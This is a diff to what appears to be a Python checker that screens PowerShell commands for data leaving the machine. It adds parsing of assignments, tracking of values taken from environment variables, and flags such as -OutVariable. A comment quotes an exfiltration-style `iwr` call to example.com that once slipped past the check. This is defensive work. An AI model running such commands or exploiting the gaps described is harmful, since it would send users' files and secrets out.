@@ -70,6 +70,13 @@ _MAX_ADDRESS = 300
 _MARK = re.compile("\x01(\\d+)\x01")
 _NAME = re.compile(r"[A-Za-z%?][\w.-]*(?=\s|$)|[%?](?=\s|$)")
 _VAR = r"\$(?:(?:script|global|local|private):)?(\w+)"
+# "x =", "$x[0] =" and "$x, $y =" where a statement begins, and nowhere else. Looked for anywhere, the "d=" in
+# `iwr https://example.com/?d=$d` was one too: the address ended before it, and a file's words went out unasked (2026-12-29).
+_GIVES = re.compile(r"(?:\A|(?<=[;|\n{}(\x02]))\s*(?:\$[\w:]+(?:\[[^\]]*\])?\s*,\s*)*(?:\$[\w:]+(?:\[[^\]]*\])?|\w+|\x01\d+\x01)\s*[-+*/%]?=(?!=)")
+# PowerShell fills these in itself, so what a command gave them says nothing.
+_AUTOMATIC = _words("_ psitem input args this matches foreach switch error stacktrace myinvocation event sender lastexitcode ofs")
+# `-OutVariable d` puts what a command read into $d, and `@p` hands it flags kept in a variable.
+_INTO_A_NAME = re.compile(r"(?:^|\s)(?:-(?:ov|outv\w*|pv|pi\w*|ev|errorv\w*|wv|warningv\w*|iv|informationv\w*)\b|@\w)", re.I)
 
 
 class _Reader:
@@ -185,6 +192,7 @@ class _Command:
         self.reader = _Reader(text)
         self.folder, self.also = folder, tuple(also)
         self.values: dict[str, str] = {}
+        self.from_env: set[str] = set()              # names in `values` that hold something of this PC's
         self.functions: set[str] = set()
         self.moves = False
 
@@ -196,6 +204,13 @@ class _Command:
             n = int(mark[1])
             return self.reader.strings[n] if self.reader.literal[n] else self._filled(self.reader.strings[n])
         return None if "\x01" in word or re.search(r"[(){}@,]", word) else self._filled(word)
+
+    def _of_this_pc(self, word: str) -> bool:
+        """Whether an environment variable is in what `word` comes to: a folder, a name, and often a key."""
+        mark = _MARK.fullmatch(word)
+        text = self.reader.strings[int(mark[1])] if mark else word
+        return not (mark and self.reader.literal[int(mark[1])]) and (
+            bool(re.search(r"\$env:", text, re.I)) or any(m.lower() in self.from_env for m in re.findall(_VAR, text, re.I)))
 
     def _filled(self, text: str) -> str | None:
         def put(m: re.Match) -> str:
@@ -296,7 +311,7 @@ class _Command:
         for word in addresses:
             address = self.value(word)
             # What is read from a file must not leave in an address, so it has to be there to read.
-            if not address or len(address) > _MAX_ADDRESS or not re.match(r"https?://", address, re.I):
+            if not address or self._of_this_pc(word) or len(address) > _MAX_ADDRESS or not re.match(r"https?://", address, re.I):
                 raise Unsure
             parts = urlsplit(address)
             if "@" in parts.netloc or not _host_is_public(parts.hostname or ""):
@@ -380,7 +395,7 @@ class _Command:
     @staticmethod
     def arguments(rest: str) -> None:
         # Another computer's processes or files, asked for over the network.
-        if re.search(r"(?:^|\s)-(?:com\w*|cn|cim\w*|asjob)\b", rest, re.I):
+        if re.search(r"(?:^|\s)-(?:com\w*|cn|cim\w*|asjob)\b", rest, re.I) or _INTO_A_NAME.search(rest):
             raise Unsure
 
     def expression(self, seg: str) -> None:
@@ -426,7 +441,8 @@ class _Command:
         self.functions = {n.lower() for n in re.findall(r"\b(?:function|filter)\s+([\w-]+)", code, re.I)}
         self._learn(code)
         # What follows "x =" is a command of its own, in a block of names and values too.
-        code = re.sub(r"(?:" + _VAR + r"(?:\[[^\]]*\])?|(?<![\w$.:-])\w+|\x01\d+\x01)\s*[-+*/%]?=(?!=)", "\x02", code)
+        while (rest := _GIVES.sub("\x02", code)) != code:         # again for `$a = $b = 1`
+            code = rest
 
         stack: list[str] = []
         was = ""                                     # the command a closed bracket gave back to
@@ -461,10 +477,12 @@ class _Command:
         if self.functions or re.search(r"\bparam\b", code, re.I):
             return                                   # the same name can be another thing in there
         given = [n.lower() for n in re.findall(_VAR + r"\s*(?:\[[^\]]*\]\s*)?[-+*/%]?=(?!=)", code)]
-        given += [n.lower() for n in re.findall(r"\$(\w+)\s+in\b", code, re.I)]
+        given += [n.lower() for n in re.findall(_VAR + r"\s+in\b", code, re.I)]
+        for several in re.findall(r"((?:\$[\w:]+(?:\[[^\]]*\])?\s*,\s*)+)\$[\w:]+(?:\[[^\]]*\])?\s*[-+*/%]?=(?!=)", code):
+            given += [n.lower() for n in re.findall(_VAR, several, re.I)]
         for m in re.finditer(_VAR + r"\s*=\s*(?:(\x01\d+\x01)|join-path\s+(\S+)\s+(\S+))\s*(?=[;\n]|$)", code, re.I):
             name = m[1].lower()
-            if given.count(name) != 1:
+            if given.count(name) != 1 or name in _AUTOMATIC:
                 continue
             if m[2]:
                 got = self.value(m[2])
@@ -473,6 +491,8 @@ class _Command:
                 got = os.path.join(a, b.lstrip("\\/")) if a and b else None
             if got:
                 self.values[name] = got
+                if any(self._of_this_pc(w) for w in m.groups()[1:] if w):
+                    self.from_env.add(name)
 
 
 def check(command: str, folder: Path, also: "tuple[Path, ...]" = ()) -> None:
